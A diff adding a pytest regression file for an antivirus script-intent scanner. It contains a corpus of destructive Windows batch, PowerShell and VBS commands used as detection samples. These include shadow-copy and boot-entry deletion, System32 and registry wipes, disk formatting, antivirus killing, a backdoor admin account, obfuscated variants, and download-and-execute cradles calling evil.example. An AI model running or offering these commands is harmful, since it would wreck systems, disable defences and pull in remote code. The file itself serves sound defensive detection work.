@@ -1,0 +1,237 @@
+"""自研脚本意图分析引擎回归：覆盖破坏性脚本、去混淆与低误报。"""
+
+from __future__ import annotations
+
+import base64
+import gzip
+from pathlib import Path
+
+import pytest
+
+from dreamav.scan import script_intent
+from dreamav.scan.script_intent import (
+    ScriptIntentScanner,
+    analyze_bytes,
+    analyze_file,
+    analyze_text,
+)
+
+MALICIOUS_SCRIPTS = {
+    "boot_entry_delete": "bcdedit /delete {current} /f\nbcdedit /delete {bootmgr} /f\nvssadmin delete shadows /all /quiet\n",
+    "boot_recovery_disable": "bcdedit /set {default} recoveryenabled no\nbcdedit /set {default} bootstatuspolicy ignoreallfailures\nvssadmin delete shadows /all /quiet\n",
+    "shadow_wmic": "wmic shadowcopy delete\nwbadmin delete catalog -quiet\n",
+    "registry_system_delete": 'reg delete "HKLM\\SYSTEM" /f\nreg delete "HKLM\\SOFTWARE" /f\n',
+    "registry_class_delete": "reg delete HKCR\\CLSID /f /va\nreg delete HKLM\\SYSTEM /f\n",
+    "registry_hive_wipe": "reg delete HKU\\.DEFAULT /f\nreg delete HKLM\\SYSTEM /f\n",
+    "system_dir_wipe": "del /f /s /q C:\\Windows\\System32\\*.*\nrd /s /q C:\\Users\\*\n",
+    "format_system": "format C: /fs:NTFS /q /y\n",
+    "diskpart_clean": "select disk 0\nclean\n",
+    "av_kill_taskkill": "taskkill /f /im MsMpEng.exe\ntaskkill /f /im 360tray.exe\n",
+    "av_service_disable": "sc config WinDefend start= disabled\nsc stop WinDefend\nnet stop WinDefend\n",
+    "account_backdoor": "net user backdoor P@ssw0rd! /add\nnet localgroup administrators backdoor /add\n",
+    "account_tamper": "net user Guest /active:yes\nnet user Administrator /active:no\n",
+    "download_certutil_exec": "certutil -urlcache -split -f http://evil.example/a.exe C:\\Users\\Public\\a.exe & start C:\\Users\\Public\\a.exe\n",
+    "powershell_download_cradle": "IEX (New-Object Net.WebClient).DownloadString('http://evil.example/a.ps1')\n",
+    "powershell_remove_system": "Remove-Item -Recurse -Force C:\\Windows\\System32\nClear-Disk -Number 0 -RemoveData\n",
+    "powershell_shadow_pipeline": "Get-CimInstance Win32_ShadowCopy | Remove-CimInstance\nRemove-Item -Recurse -Force C:\\Windows\\System32\n",
+    "batch_caret_obfuscation": "v^s^s^a^d^m^i^n delete shadows /all /quiet\nb^c^d^e^d^i^t /delete {current} /f\nr^e^g delete HKLM\\SYSTEM /f\n",
+    "batch_var_concat": "set a=vs& set b=sadmin& set c=de& set d=lete& %a%%b% %c%%d% shadows /all /quiet\n",
+    "batch_substring": "set x=vssadmin delete shadows /all /quiet\n%x:~0,8% %x:~9,6% %x:~16,7% /all /quiet\n",
+    "echo_dropper": "echo vssadmin delete shadows /all /quiet>>drop.bat\ncall drop.bat\n",
+    "vbs_shell_run": 'Set sh = CreateObject("WScript.Shell")\r\nsh.Run "cmd /c vssadmin delete shadows /all /quiet", 0\r\n',
+    "reg_policy_lock": 'reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v DisableTaskMgr /t REG_DWORD /d 1 /f\nreg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v DisableRegistryTools /t REG_DWORD /d 1 /f\n',
+    "wmic_delete_shadow": "wmic shadowcopy delete\nreg delete HKLM\\SYSTEM /f\n",
+    "dollar_env_delete": "Remove-Item -Recurse -Force $env:Windir\\System32\n",
+    "start_opt_title": 'start /min "" cmd /c vssadmin delete shadows /all /quiet\n',
+    "variable_amp": 'set "x=vssadmin delete shadows /all /quiet & bcdedit /delete {current} /f"\n%x%\n',
+    "for_loop_wipe": 'for /d %%i in (C:\\Windows\\*) do rd /s /q "%%i"\n',
+    "powershell_pipeline_wipe": "Get-ChildItem C:\\Windows\\System32 -Recurse | Remove-Item -Force\n",
+    "powershell_block": 'powershell -Command "& { vssadmin delete shadows /all /quiet; bcdedit /delete {current} /f }"\n',
+    "wmic_process_create": 'wmic process call create "cmd /c vssadmin delete shadows /all /quiet"\n',
+    "full_path_cmd": 'C:\\Windows\\System32\\cmd.exe /c "reg delete HKLM\\SYSTEM /f"\n',
+    "comspec_wrapper": '%comspec% /c vssadmin delete shadows /all /quiet\n',
+    "ps_userprofile_wipe": "Remove-Item -Recurse -Force $env:USERPROFILE\n",
+}
+
+BENIGN_SCRIPTS = {
+    "echo_only": "echo bcdedit /delete {current} /f\necho vssadmin delete shadows /all /quiet\necho reg delete HKLM\\SYSTEM /f\n",
+    "rem_only": "rem bcdedit /delete {current} /f\n:: vssadmin delete shadows /all /quiet\n",
+    "queries": "@echo off\nbcdedit /enum\nvssadmin list shadows\nreg query HKLM\\SYSTEM\nsc query WinDefend\ntasklist | findstr /i MsMpEng\nnet user\nnet localgroup administrators\nipconfig /all\nexit /b 0\n",
+    "bcdedit_help": "bcdedit /?\nbcdedit /enum {current}\n",
+    "reg_export": "reg export HKLM\\SYSTEM backup.reg /y\n",
+    "reg_delete_app": "reg delete HKCU\\Software\\MyApp /f\nreg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\MyApp\" /f\n",
+    "temp_cleanup": "del /q %TEMP%\\*.tmp\ndel /f /q C:\\Windows\\Temp\\*.log\nrd /s /q \"%TEMP%\\cache\"\nrd /s /q C:\\Build\\out\n",
+    "ps_temp_cleanup": "Remove-Item -Recurse -Force $env:TEMP\\build\nRemove-Item -Recurse -Force C:\\Users\\dev\\project\\node_modules\n",
+    "single_account_add": "net user backup /add\n",
+    "single_account_disable": "net user Administrator /active:no\n",
+    "single_account_enable": "net user Guest /active:yes\n",
+    "app_service": "sc stop MyAppService\nsc config MyApp start= disabled\nsc query WinDefend\n",
+    "normal_taskkill": "taskkill /f /im notepad.exe\ntaskkill /f /im MyApp.exe\ntaskkill /f /im explorer.exe\n",
+    "normal_download": "certutil -hashfile setup.bin SHA256\nInvoke-WebRequest -Uri https://example.com/installer.msi -OutFile C:\\Temp\\installer.msi\nbitsadmin /transfer job http://example.com/file C:\\Temp\\file\nStart-BitsTransfer -Source https://example.com/a.zip -Destination C:\\Temp\\a.zip\n",
+    "format_other_drive": "format D: /fs:exFAT /q /y\n",
+    "diskpart_list": "diskpart\nexit\n",
+    "reg_add_normal": "reg add HKCU\\Software\\MyApp /v Setting /d 1 /f\n",
+    "ps_query": "Get-Service WinDefend\nGet-Process MsMpEng\nStop-Service -Name MyAppService\nRemove-LocalUser -Name olduser\n",
+    "ps_write_host": "Write-Host \"bcdedit /delete {current} /f\"\n# vssadmin delete shadows /all /quiet\n",
+    "vbs_notepad": 'Set sh = CreateObject("WScript.Shell")\r\nsh.Run "notepad.exe", 1\r\n',
+    "batch_backup": "@echo off\nsetlocal\nset SRC=C:\\src\nset DST=D:\\backup\nrobocopy \"%SRC%\" \"%DST%\" /mir\necho backup done\npause\n",
+    "grep_for_danger_words": "for /f \"delims=\" %%i in (list.txt) do echo %%i\nfindstr /i \"bcdedit vssadmin\" log.txt\n",
+    "single_av_kill_context": "sc query WinDefend\n",
+    "format_help": "format /?\n",
+    "bcdedit_export": "bcdedit /export C:\\backup\\bcdbackup\n",
+    "certutil_decode_benign": "certutil -decode input.b64 output.bin\n",
+    "non_script_js": "const msg = 'bcdedit /delete {current} /f'; console.log(msg);\n",
+    "for_loop_temp_clean": 'for /d %%i in (%TEMP%\\*) do rd /s /q "%%i"\n',
+    "ps_pipeline_temp": "Get-ChildItem $env:TEMP\\cache -Recurse | Remove-Item -Force\n",
+    "start_notepad": 'start "" /min notepad.exe\n',
+    "wmic_list_shadow": "wmic shadowcopy list\n",
+    "ps_block_benign": 'powershell -Command "& { Get-Service WinDefend }"\n',
+    "start_user_txt": "start C:\\Users\\Public\\readme.txt\n",
+}
+
+
+def test_cmd_bat_infected_real_sample_is_detected() -> None:
+    sample = Path(r"D:\CMD.bat.infected")
+    if not sample.is_file():
+        pytest.skip("用户样本不存在")
+    res = analyze_file(sample)
+    assert res.verdict == "malicious"
+    assert res.score >= 0.74
+    assert "KillWin" in res.families
+    assert "Ransom" in res.families
+    assert "intent_boot_entry_delete" in res.signals
+    assert "intent_registry_hive_delete" in res.signals
+    assert "intent_shadow_wipe" in res.signals
+
+
+def test_cmd_bat_infected_content_without_extension_is_detected() -> None:
+    payload = b"bcdedit /delete {current} /f\r\nreg delete \"HKLM\\SYSTEM\" /f\r\nvssadmin delete shadows /all /quiet\r\n"
+    res = analyze_bytes(payload, filename="CMD.bat.infected")
+    assert res.verdict == "malicious"
+    res2 = analyze_bytes(payload, filename="renamed.tmp")
+    assert res2.verdict == "malicious"
+
+
+@pytest.mark.parametrize("name,script", sorted(MALICIOUS_SCRIPTS.items()))
+def test_malicious_script_corpus_detected(name: str, script: str) -> None:
+    suffix = (
+        ".vbs" if name.startswith("vbs_")
+        else (".ps1" if name.startswith(("powershell_", "ps_")) else ".bat")
+    )
+    res = analyze_text(script, filename=f"{name}{suffix}")
+    assert res.verdict in ("suspicious", "malicious"), (name, res.to_dict())
+    assert res.score >= 0.35
+
+
+@pytest.mark.parametrize("name,script", sorted(BENIGN_SCRIPTS.items()))
+def test_benign_script_corpus_has_no_false_positive(name: str, script: str) -> None:
+    suffix = (
+        ".vbs" if name.startswith("vbs_")
+        else (".ps1" if name.startswith(("ps_", "powershell_")) else ".bat")
+    )
+    if name == "non_script_js":
+        suffix = ".js"
+    res = analyze_text(script, filename=f"{name}{suffix}")
+    assert res.verdict == "clean", (name, res.to_dict())
+
+
+def test_powershell_encoded_command_is_decoded_and_detected() -> None:
+    payload = "vssadmin delete shadows /all /quiet; bcdedit /delete {current} /f"
+    enc = base64.b64encode(payload.encode("utf-16-le")).decode()
+    ps = f"powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand {enc}\n"
+    res = analyze_text(ps, filename="run.ps1")
+    assert res.verdict == "malicious"
+    assert "intent_shadow_wipe" in res.signals
+    assert "intent_boot_entry_delete" in res.signals
+    assert any(f.decoded for f in res.findings)
+
+
+def test_ps_frombase64string_iex_is_decoded() -> None:
+    inner = "vssadmin delete shadows /all /quiet; reg delete HKLM\\SYSTEM /f; bcdedit /delete {current} /f"
+    enc = base64.b64encode(inner.encode("utf-16-le")).decode()
+    ps = f"$p = [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('{enc}')); IEX $p\n"
+    res = analyze_text(ps, filename="stage.ps1")
+    assert res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in res.signals
+
+
+def test_wrapper_recursion_and_obfuscation_support() -> None:
+    res = analyze_text(
+        'Set sh = CreateObject("WScript.Shell")\r\n'
+        'sh.Run "cmd /c p^o^w^e^r^s^h^e^l^l -w hidden -enc '
+        + base64.b64encode("vssadmin delete shadows /all /quiet".encode("utf-16-le")).decode()
+        + '", 0\r\n'
+    )
+    assert res.verdict != "clean"
+    assert any(f.id in ("intent_shadow_wipe", "intent_av_disarm") for f in res.findings)
+
+
+def test_scan_directory_collects_findings(tmp_path: Path) -> None:
+    good = tmp_path / "good.bat"
+    good.write_text("@echo off\necho hello\n", encoding="utf-8")
+    bad = tmp_path / "bad.cmd"
+    bad.write_text("vssadmin delete shadows /all /quiet\n", encoding="utf-8")
+    scanner = ScriptIntentScanner()
+    hits = scanner.scan_directory(tmp_path)
+    paths = {Path(p).name for p, _ in hits}
+    assert paths == {"bad.cmd"}
+    assert hits[0][1].verdict == "suspicious"
+
+
+def test_binary_file_is_not_flagged(tmp_path: Path) -> None:
+    p = tmp_path / "sample.exe"
+    p.write_bytes(b"MZ\x90\x00" + b"\x00" * 100 + b"vssadmin delete shadows /all /quiet")
+    res = script_intent.analyze_file(p)
+    assert res.verdict == "clean"
+    assert res.kind == "binary"
+
+
+def test_gzip_compressed_encoded_command_is_decoded() -> None:
+    payload = "vssadmin delete shadows /all /quiet; reg delete HKLM\\SYSTEM /f; bcdedit /delete {current} /f"
+    blob = base64.b64encode(gzip.compress(payload.encode("utf-8"))).decode()
+    ps = f"powershell -NoProfile -EncodedCommand {blob}\n"
+    res = analyze_text(ps, filename="packed.ps1")
+    assert res.verdict == "malicious"
+    assert "intent_shadow_wipe" in res.signals
+    assert any(f.decoded for f in res.findings)
+
+
+def test_engine_integration_reports_motif_malicious_for_infected_sample() -> None:
+    from dreamav.scan.engine import ScanEngine
+    from dreamav.scan.verdict import Verdict
+
+    engine = ScanEngine(
+        use_tree=False, use_cnn=False, use_yara=False, use_hashes=False,
+        use_packers=False, use_enzyme=False, use_vision=False,
+    )
+    payload = (
+        b"bcdedit /delete {current} /f\r\n"
+        b"reg delete \"HKLM\\SYSTEM\" /f\r\n"
+        b"vssadmin delete shadows /all /quiet\r\n"
+    )
+    res = engine.scan_bytes(payload, label="CMD.bat.infected")
+    assert res.verdict is Verdict.MALICIOUS
+    assert res.detection.startswith("Motif:")
+    assert res.script is not None
+    assert res.script["intent"]["verdict"] == "malicious"
+    assert "intent_boot_entry_delete" in res.script["signals"]
+    assert any("脚本破坏行为分析" in reason for reason in res.reasons)
+
+
+def test_engine_integration_keeps_benign_echo_script_clean() -> None:
+    from dreamav.scan.engine import ScanEngine
+    from dreamav.scan.verdict import Verdict
+
+    engine = ScanEngine(
+        use_tree=False, use_cnn=False, use_yara=False, use_hashes=False,
+        use_packers=False, use_enzyme=False, use_vision=False,
+    )
+    payload = (
+        b"@echo off\r\n"
+        b"echo bcdedit /delete {current} /f\r\n"
+        b"echo vssadmin delete shadows /all /quiet\r\n"
+        b"reg query HKLM\\SYSTEM\r\n"
+    )
+    res = engine.scan_bytes(payload, label="example.bat")
+    assert res.verdict is Verdict.CLEAN
+    assert res.detection == ""
